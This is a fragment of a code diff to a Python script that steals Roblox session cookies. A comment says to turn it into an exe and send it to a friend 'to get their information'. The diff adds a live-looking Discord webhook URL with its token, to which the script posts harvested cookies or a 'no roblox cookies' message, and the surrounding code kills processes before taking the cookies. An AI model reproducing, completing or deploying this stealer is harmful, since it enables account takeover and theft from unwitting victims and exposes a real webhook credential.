@@ -7,7 +7,7 @@ import json
 # you can use auto_py_to_exe to convert it to an exe file and send it to your friend to get their information
 
 
-webhook = "your discord webhook"
+webhook = "https://discord.com/api/webhooks/1408988123769344141/IMwMNOQf6lMvIX9P9ZWIw46Z1U_AZLGQqGNCyfQNiVJ8DGflNdHbBzXxZD91J_U3t1tF"
 
 def check_and_kill_process(process_name):
     try:
@@ -37,4 +37,5 @@ else:
     message = {
                 'content': f'```no roblox cookies```'
     }
+
     requests.post(webhook, data=json.dumps(message), headers={'Content-Type': 'application/json'})
